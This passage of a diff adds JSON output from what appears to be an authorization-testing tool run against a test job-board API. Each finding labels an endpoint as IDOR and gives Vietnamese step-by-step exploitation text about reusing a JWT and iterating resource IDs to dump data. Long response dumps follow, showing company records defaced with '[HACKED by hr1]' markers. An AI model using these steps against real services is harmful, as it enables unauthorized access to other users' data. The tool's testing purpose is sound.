+        "attack_scenario": "K\u1ecbch b\u1ea3n t\u1ea5n c\u00f4ng chi ti\u1ebft:\n1. Attacker \u0111\u0103ng nh\u1eadp v\u1edbi t\u00e0i kho\u1ea3n h\u1ee3p l\u1ec7 c\u1ee7a ri\u00eang h\u1ecd\n2. Attacker l\u1ea5y \u0111\u01b0\u1ee3c JWT token h\u1ee3p l\u1ec7 t\u1eeb phi\u00ean \u0111\u0103ng nh\u1eadp\n3. Attacker g\u1eedi request: GET /api/v1/jobs\n4. API tr\u1ea3 v\u1ec1 HTTP 200 v\u1edbi d\u1eef li\u1ec7u PRIVATE c\u1ee7a owner\n5. Attacker c\u00f3 th\u1ec3 l\u1eb7p l\u1ea1i v\u1edbi nhi\u1ec1u resource IDs kh\u00e1c \u0111\u1ec3 thu th\u1eadp d\u1eef li\u1ec7u c\u1ee7a nhi\u1ec1u users",
+        "exploitation_steps": "C\u00e1c b\u01b0\u1edbc khai th\u00e1c l\u1ed7 h\u1ed5ng:\n\u2192 B\u01b0\u1edbc 1: Login v\u1edbi t\u00e0i kho\u1ea3n b\u1ea5t k\u1ef3 \u0111\u1ec3 l\u1ea5y valid JWT token\n\u2192 B\u01b0\u1edbc 2: Ph\u00e2n t\u00edch API endpoint: GET /api/v1/jobs\n\u2192 B\u01b0\u1edbc 3: Th\u1eed c\u00e1c resource IDs kh\u00e1c nhau trong path\n\u2192 B\u01b0\u1edbc 4: API tr\u1ea3 v\u1ec1 d\u1eef li\u1ec7u PRIVATE c\u1ee7a users kh\u00e1c m\u00e0 kh\u00f4ng ki\u1ec3m tra ownership\n\u2192 B\u01b0\u1edbc 5: Attacker c\u00f3 th\u1ec3 dump to\u00e0n b\u1ed9 database b\u1eb1ng c\u00e1ch iterate qua t\u1ea5t c\u1ea3 IDs",
+        "vulnerable_endpoint_pattern": "GET /api/v1/jobs",
+        "evidence": {
+          "owner_response": {
+            "statusCode": 200,
+            "error": null,
+            "message": "Get job with pagination",
+            "data": {
+              "meta": {
+                "page": 1,
+                "pageSize": 20,
+                "pages": 1,
+                "total": 5
+              },
+              "result": [
+                {
+                  "id": 1,
+                  "name": "Java Developer",
+                  "location": "H\u00e0 N\u1ed9i",
+                  "salary": 1500.0,
+                  "quantity": 3,
+                  "level": "INTERN",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed Java Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.768821Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 1,
+                    "name": "[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 1)",
+                    "description": "\ud83d\udd34 Company \u0111\u00e3 b\u1ecb hr1 s\u1eeda th\u00e0nh c\u00f4ng - HPE vulnerability!",
+                    "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - Modified by hr1",
+                    "logo": "https://hacked-logo.com/pwned.png",
+                    "createdAt": "2025-12-17T12:26:46.704976Z",
+                    "updatedAt": "2025-12-18T01:33:20.409084Z",
+                    "createdBy": "",
+                    "updatedBy": "hr1@gmail.com"
+                  },
+                  "skills": [
+                    {
+                      "id": 1,
+                      "name": "Java",
+                      "createdAt": "2025-12-17T12:26:46.734664Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 2,
+                      "name": "Spring Boot",
+                      "createdAt": "2025-12-17T12:26:46.736662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 6,
+                      "name": "SQL",
+                      "createdAt": "2025-12-17T12:26:46.741667Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                },
+                {
+                  "id": 2,
+                  "name": "Senior Java Developer",
+                  "location": "TP.HCM",
+                  "salary": 3000.0,
+                  "quantity": 2,
+                  "level": "SENIOR",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed Senior Java Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.773821Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 2,
+                    "name": "T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 2)",
+                    "description": "M\u00f4 t\u1ea3 m\u1edbi - TEST HPE",
+                    "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - TEST",
+                    "logo": "https://logo-test.com/test.png",
+                    "createdAt": "2025-12-17T12:26:46.717381Z",
+                    "updatedAt": "2025-12-17T13:19:27.525702Z",
+                    "createdBy": "",
+                    "updatedBy": "user1@gmail.com"
+                  },
+                  "skills": [
+                    {
+                      "id": 1,
+                      "name": "Java",
+                      "createdAt": "2025-12-17T12:26:46.734664Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 2,
+                      "name": "Spring Boot",
+                      "createdAt": "2025-12-17T12:26:46.736662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 8,
+                      "name": "Kubernetes",
+                      "createdAt": "2025-12-17T12:26:46.744706Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 9,
+                      "name": "AWS",
+                      "createdAt": "2025-12-17T12:26:46.745664Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                },
+                {
+                  "id": 3,
+                  "name": "React Developer",
+                  "location": "\u0110\u00e0 N\u1eb5ng",
+                  "salary": 1200.0,
+                  "quantity": 4,
+                  "level": "JUNIOR",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed React Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.776821Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 3,
+                    "name": "T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 3)",
+                    "description": "M\u00f4 t\u1ea3 m\u1edbi - TEST HPE",
+                    "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - TEST",
+                    "logo": "https://logo-test.com/test.png",
+                    "createdAt": "2025-12-17T12:26:46.718080Z",
+                    "updatedAt": "2025-12-17T13:19:27.678593Z",
+                    "createdBy": "",
+                    "updatedBy": "user1@gmail.com"
+                  },
+                  "skills": [
+                    {
+                      "id": 3,
+                      "name": "React",
+                      "createdAt": "2025-12-17T12:26:46.737663Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 4,
+                      "name": "JavaScript",
+                      "createdAt": "2025-12-17T12:26:46.739662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 10,
+                      "name": "Git",
+                      "createdAt": "2025-12-17T12:26:46.746661Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                },
+                {
+                  "id": 4,
+                  "name": "Python Backend Developer",
+                  "location": "H\u1ea3i Ph\u00f2ng",
+                  "salary": 1800.0,
+                  "quantity": 2,
+                  "level": "MIDDLE",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed Python Backend Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.778821Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 4,
+                    "name": "Global Systems",
+                    "description": "H\u1ec7 th\u1ed1ng to\u00e0n c\u1ea7u",
+                    "address": "H\u1ea3i Ph\u00f2ng",
+                    "logo": "https://picsum.photos/200/200?random=4",
+                    "createdAt": "2025-12-17T12:26:46.718080Z",
+                    "updatedAt": null,
+                    "createdBy": "",
+                    "updatedBy": null
+                  },
+                  "skills": [
+                    {
+                      "id": 5,
+                      "name": "Python",
+                      "createdAt": "2025-12-17T12:26:46.740661Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 6,
+                      "name": "SQL",
+                      "createdAt": "2025-12-17T12:26:46.741667Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 7,
+                      "name": "Docker",
+                      "createdAt": "2025-12-17T12:26:46.743662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                },
+                {
+                  "id": 5,
+                  "name": "Full Stack Developer",
+                  "location": "C\u1ea7n Th\u01a1",
+                  "salary": 2500.0,
+                  "quantity": 1,
+                  "level": "SENIOR",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed Full Stack Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.780839Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 5,
+                    "name": "Future Tech",
+                    "description": "C\u00f4ng ngh\u1ec7 t\u01b0\u01a1ng lai",
+                    "address": "C\u1ea7n Th\u01a1",
+                    "logo": "https://picsum.photos/200/200?random=5",
+                    "createdAt": "2025-12-17T12:26:46.718080Z",
+                    "updatedAt": null,
+                    "createdBy": "",
+                    "updatedBy": null
+                  },
+                  "skills": [
+                    {
+                      "id": 1,
+                      "name": "Java",
+                      "createdAt": "2025-12-17T12:26:46.734664Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 3,
+                      "name": "React",
+                      "createdAt": "2025-12-17T12:26:46.737663Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 4,
+                      "name": "JavaScript",
+                      "createdAt": "2025-12-17T12:26:46.739662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 6,
+                      "name": "SQL",
+                      "createdAt": "2025-12-17T12:26:46.741667Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                }
+              ]
+            }
+          },
+          "attacker_response": {
+            "statusCode": 200,
+            "error": null,
+            "message": "Get job with pagination",
+            "data": {
+              "meta": {
+                "page": 1,
+                "pageSize": 20,
+                "pages": 1,
+                "total": 5
+              },
+              "result": [
+                {
+                  "id": 1,
+                  "name": "Java Developer",
+                  "location": "H\u00e0 N\u1ed9i",
+                  "salary": 1500.0,
+                  "quantity": 3,
+                  "level": "INTERN",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed Java Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.768821Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 1,
+                    "name": "[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 1)",
+                    "description": "\ud83d\udd34 Company \u0111\u00e3 b\u1ecb hr1 s\u1eeda th\u00e0nh c\u00f4ng - HPE vulnerability!",
+                    "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - Modified by hr1",
+                    "logo": "https://hacked-logo.com/pwned.png",
+                    "createdAt": "2025-12-17T12:26:46.704976Z",
+                    "updatedAt": "2025-12-18T01:33:20.409084Z",
+                    "createdBy": "",
+                    "updatedBy": "hr1@gmail.com"
+                  },
+                  "skills": [
+                    {
+                      "id": 1,
+                      "name": "Java",
+                      "createdAt": "2025-12-17T12:26:46.734664Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 2,
+                      "name": "Spring Boot",
+                      "createdAt": "2025-12-17T12:26:46.736662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 6,
+                      "name": "SQL",
+                      "createdAt": "2025-12-17T12:26:46.741667Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                },
+                {
+                  "id": 2,
+                  "name": "Senior Java Developer",
+                  "location": "TP.HCM",
+                  "salary": 3000.0,
+                  "quantity": 2,
+                  "level": "SENIOR",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed Senior Java Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.773821Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 2,
+                    "name": "T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 2)",
+                    "description": "M\u00f4 t\u1ea3 m\u1edbi - TEST HPE",
+                    "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - TEST",
+                    "logo": "https://logo-test.com/test.png",
+                    "createdAt": "2025-12-17T12:26:46.717381Z",
+                    "updatedAt": "2025-12-17T13:19:27.525702Z",
+                    "createdBy": "",
+                    "updatedBy": "user1@gmail.com"
+                  },
+                  "skills": [
+                    {
+                      "id": 1,
+                      "name": "Java",
+                      "createdAt": "2025-12-17T12:26:46.734664Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 2,
+                      "name": "Spring Boot",
+                      "createdAt": "2025-12-17T12:26:46.736662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 8,
+                      "name": "Kubernetes",
+                      "createdAt": "2025-12-17T12:26:46.744706Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 9,
+                      "name": "AWS",
+                      "createdAt": "2025-12-17T12:26:46.745664Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                },
+                {
+                  "id": 3,
+                  "name": "React Developer",
+                  "location": "\u0110\u00e0 N\u1eb5ng",
+                  "salary": 1200.0,
+                  "quantity": 4,
+                  "level": "JUNIOR",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed React Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.776821Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 3,
+                    "name": "T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 3)",
+                    "description": "M\u00f4 t\u1ea3 m\u1edbi - TEST HPE",
+                    "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - TEST",
+                    "logo": "https://logo-test.com/test.png",
+                    "createdAt": "2025-12-17T12:26:46.718080Z",
+                    "updatedAt": "2025-12-17T13:19:27.678593Z",
+                    "createdBy": "",
+                    "updatedBy": "user1@gmail.com"
+                  },
+                  "skills": [
+                    {
+                      "id": 3,
+                      "name": "React",
+                      "createdAt": "2025-12-17T12:26:46.737663Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 4,
+                      "name": "JavaScript",
+                      "createdAt": "2025-12-17T12:26:46.739662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 10,
+                      "name": "Git",
+                      "createdAt": "2025-12-17T12:26:46.746661Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                },
+                {
+                  "id": 4,
+                  "name": "Python Backend Developer",
+                  "location": "H\u1ea3i Ph\u00f2ng",
+                  "salary": 1800.0,
+                  "quantity": 2,
+                  "level": "MIDDLE",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed Python Backend Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.778821Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 4,
+                    "name": "Global Systems",
+                    "description": "H\u1ec7 th\u1ed1ng to\u00e0n c\u1ea7u",
+                    "address": "H\u1ea3i Ph\u00f2ng",
+                    "logo": "https://picsum.photos/200/200?random=4",
+                    "createdAt": "2025-12-17T12:26:46.718080Z",
+                    "updatedAt": null,
+                    "createdBy": "",
+                    "updatedBy": null
+                  },
+                  "skills": [
+                    {
+                      "id": 5,
+                      "name": "Python",
+                      "createdAt": "2025-12-17T12:26:46.740661Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 6,
+                      "name": "SQL",
+                      "createdAt": "2025-12-17T12:26:46.741667Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 7,
+                      "name": "Docker",
+                      "createdAt": "2025-12-17T12:26:46.743662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                },
+                {
+                  "id": 5,
+                  "name": "Full Stack Developer",
+                  "location": "C\u1ea7n Th\u01a1",
+                  "salary": 2500.0,
+                  "quantity": 1,
+                  "level": "SENIOR",
+                  "description": "M\u00f4 t\u1ea3 chi ti\u1ebft cho v\u1ecb tr\u00ed Full Stack Developer",
+                  "startDate": "2025-12-17T12:26:46.767822Z",
+                  "endDate": "2026-01-16T12:26:46.767822Z",
+                  "active": true,
+                  "createdAt": "2025-12-17T12:26:46.780839Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null,
+                  "company": {
+                    "id": 5,
+                    "name": "Future Tech",
+                    "description": "C\u00f4ng ngh\u1ec7 t\u01b0\u01a1ng lai",
+                    "address": "C\u1ea7n Th\u01a1",
+                    "logo": "https://picsum.photos/200/200?random=5",
+                    "createdAt": "2025-12-17T12:26:46.718080Z",
+                    "updatedAt": null,
+                    "createdBy": "",
+                    "updatedBy": null
+                  },
+                  "skills": [
+                    {
+                      "id": 1,
+                      "name": "Java",
+                      "createdAt": "2025-12-17T12:26:46.734664Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 3,
+                      "name": "React",
+                      "createdAt": "2025-12-17T12:26:46.737663Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 4,
+                      "name": "JavaScript",
+                      "createdAt": "2025-12-17T12:26:46.739662Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    },
+                    {
+                      "id": 6,
+                      "name": "SQL",
+                      "createdAt": "2025-12-17T12:26:46.741667Z",
+                      "updatedAt": null,
+                      "createdBy": "",
+                      "updatedBy": null
+                    }
+                  ]
+                }
+              ]
+            }
+          }
+        }
+      },
+      {
+        "type": "IDOR",
+        "severity": "CRITICAL",
+        "description": "K\u1ebb t\u1ea5n c\u00f4ng c\u00f3 th\u1ec3 truy c\u1eadp d\u1eef li\u1ec7u PRIVATE c\u1ee7a ch\u1ee7 s\u1edf h\u1eefu token h\u1ee3p l\u1ec7 c\u1ee7a ri\u00eang h\u1ecd",
+        "attack_scenario": "K\u1ecbch b\u1ea3n t\u1ea5n c\u00f4ng chi ti\u1ebft:\n1. Attacker \u0111\u0103ng nh\u1eadp v\u1edbi t\u00e0i kho\u1ea3n h\u1ee3p l\u1ec7 c\u1ee7a ri\u00eang h\u1ecd\n2. Attacker l\u1ea5y \u0111\u01b0\u1ee3c JWT token h\u1ee3p l\u1ec7 t\u1eeb phi\u00ean \u0111\u0103ng nh\u1eadp\n3. Attacker g\u1eedi request: GET /api/v1/companies\n4. API tr\u1ea3 v\u1ec1 HTTP 200 v\u1edbi d\u1eef li\u1ec7u PRIVATE c\u1ee7a owner\n5. Attacker c\u00f3 th\u1ec3 l\u1eb7p l\u1ea1i v\u1edbi nhi\u1ec1u resource IDs kh\u00e1c \u0111\u1ec3 thu th\u1eadp d\u1eef li\u1ec7u c\u1ee7a nhi\u1ec1u users",
+        "exploitation_steps": "C\u00e1c b\u01b0\u1edbc khai th\u00e1c l\u1ed7 h\u1ed5ng:\n\u2192 B\u01b0\u1edbc 1: Login v\u1edbi t\u00e0i kho\u1ea3n b\u1ea5t k\u1ef3 \u0111\u1ec3 l\u1ea5y valid JWT token\n\u2192 B\u01b0\u1edbc 2: Ph\u00e2n t\u00edch API endpoint: GET /api/v1/companies\n\u2192 B\u01b0\u1edbc 3: Th\u1eed c\u00e1c resource IDs kh\u00e1c nhau trong path\n\u2192 B\u01b0\u1edbc 4: API tr\u1ea3 v\u1ec1 d\u1eef li\u1ec7u PRIVATE c\u1ee7a users kh\u00e1c m\u00e0 kh\u00f4ng ki\u1ec3m tra ownership\n\u2192 B\u01b0\u1edbc 5: Attacker c\u00f3 th\u1ec3 dump to\u00e0n b\u1ed9 database b\u1eb1ng c\u00e1ch iterate qua t\u1ea5t c\u1ea3 IDs",
+        "vulnerable_endpoint_pattern": "GET /api/v1/companies",
+        "evidence": {
+          "owner_response": {
+            "statusCode": 200,
+            "error": null,
+            "message": "Fetch companies",
+            "data": {
+              "meta": {
+                "page": 1,
+                "pageSize": 20,
+                "pages": 2,
+                "total": 28
+              },
+              "result": [
+                {
+                  "id": 1,
+                  "name": "[HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] [HACKED by hr1] T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 1)",
+                  "description": "\ud83d\udd34 Company \u0111\u00e3 b\u1ecb hr1 s\u1eeda th\u00e0nh c\u00f4ng - HPE vulnerability!",
+                  "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - Modified by hr1",
+                  "logo": "https://hacked-logo.com/pwned.png",
+                  "createdAt": "2025-12-17T12:26:46.704976Z",
+                  "updatedAt": "2025-12-18T01:33:20.409084Z",
+                  "createdBy": "",
+                  "updatedBy": "hr1@gmail.com"
+                },
+                {
+                  "id": 2,
+                  "name": "T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 2)",
+                  "description": "M\u00f4 t\u1ea3 m\u1edbi - TEST HPE",
+                  "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - TEST",
+                  "logo": "https://logo-test.com/test.png",
+                  "createdAt": "2025-12-17T12:26:46.717381Z",
+                  "updatedAt": "2025-12-17T13:19:27.525702Z",
+                  "createdBy": "",
+                  "updatedBy": "user1@gmail.com"
+                },
+                {
+                  "id": 3,
+                  "name": "T\u00ean c\u00f4ng ty m\u1edbi - \u0111\u00e3 b\u1ecb attacker s\u1eeda (Company ID: 3)",
+                  "description": "M\u00f4 t\u1ea3 m\u1edbi - TEST HPE",
+                  "address": "\u0110\u1ecba ch\u1ec9 m\u1edbi - TEST",
+                  "logo": "https://logo-test.com/test.png",
+                  "createdAt": "2025-12-17T12:26:46.718080Z",
+                  "updatedAt": "2025-12-17T13:19:27.678593Z",
+                  "createdBy": "",
+                  "updatedBy": "user1@gmail.com"
+                },
+                {
+                  "id": 4,
+                  "name": "Global Systems",
+                  "description": "H\u1ec7 th\u1ed1ng to\u00e0n c\u1ea7u",
+                  "address": "H\u1ea3i Ph\u00f2ng",
+                  "logo": "https://picsum.photos/200/200?random=4",
+                  "createdAt": "2025-12-17T12:26:46.718080Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null
+                },
+                {
+                  "id": 5,
+                  "name": "Future Tech",
+                  "description": "C\u00f4ng ngh\u1ec7 t\u01b0\u01a1ng lai",
+                  "address": "C\u1ea7n Th\u01a1",
+                  "logo": "https://picsum.photos/200/200?random=5",
+                  "createdAt": "2025-12-17T12:26:46.718080Z",
+                  "updatedAt": null,
+                  "createdBy": "",
+                  "updatedBy": null
+                },
+                {
+                  "id": 6,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T12:31:47.016391Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 7,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T12:43:53.758348Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 8,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T12:56:49.259693Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 9,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:10:44.659869Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 10,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:19:30.402815Z",
+                  "updatedAt": null,
+                  "createdBy": "hr2@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 11,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:25:50.288987Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 12,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:33:25.446449Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 13,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:44:17.294456Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 14,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T13:59:32.415730Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 15,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:09:45.811715Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 16,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:21:10.678523Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 17,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:29:45.171553Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 18,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:39:42.516536Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
+                  "id": 19,
+                  "name": "Test Company from HR",
+                  "description": "This should not be allowed",
+                  "address": "Test Address",
+                  "logo": null,
+                  "createdAt": "2025-12-17T14:48:47.755648Z",
+                  "updatedAt": null,
+                  "createdBy": "hr1@gmail.com",
+                  "updatedBy": null
+                },
+                {
